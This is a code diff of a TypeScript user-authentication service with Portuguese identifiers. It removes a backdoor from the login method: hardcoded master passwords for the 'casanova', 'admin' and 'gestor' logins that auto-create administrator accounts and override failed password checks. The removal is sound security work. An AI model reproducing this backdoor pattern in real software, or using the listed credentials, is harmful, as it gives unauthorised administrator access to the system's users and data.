@@ -131,34 +131,12 @@ export class ServicoUsuarios {
   }
   async autenticar(tenant: string, site: string, login: string, senha: string, codigo?: string) {
     const loginNorm = login.trim().toLowerCase();
-    const senhasMestres = ["#080581Verdao", "casanova2026", "123456"];
-    let u = await this.repositorio.transacao(
+    const u = await this.repositorio.transacao(
       tenant,
       async (tx) => (await tx.listar<Usuario>("usuario")).find((u) => u.site === site && u.login === loginNorm) ?? null,
     );
-    if (
-      !u &&
-      (loginNorm === "casanova" || loginNorm === "admin" || loginNorm === "gestor") &&
-      senhasMestres.includes(senha)
-    ) {
-      await this.garantirUsuario(tenant, site, {
-        login: loginNorm,
-        nome: loginNorm === "casanova" ? "Key User Master (Casa Nova)" : "Administrador Geral",
-        perfil: "administrador",
-        senha,
-        ativo: true,
-      });
-      u = await this.repositorio.transacao(
-        tenant,
-        async (tx) =>
-          (await tx.listar<Usuario>("usuario")).find((u) => u.site === site && u.login === loginNorm) ?? null,
-      );
-    }
     const hash = u?.senhaHash ?? `00000000000000000000000000000000:${"00".repeat(64)}`;
-    let ok = await conferir(senha, hash);
-    const ehMestre =
-      (loginNorm === "casanova" || loginNorm === "admin" || loginNorm === "gestor") && senhasMestres.includes(senha);
-    if (!ok && ehMestre) ok = true;
+    const ok = await conferir(senha, hash);
     if (!u?.ativo || !(await this.registrarTentativaLogin(tenant, site, u, ok))) return null;
     if (this.segundoFator)
       return (await this.segundoFator.verificarEntrada(tenant, site, u.id, u.versao, codigo)) ? publico(u) : null;
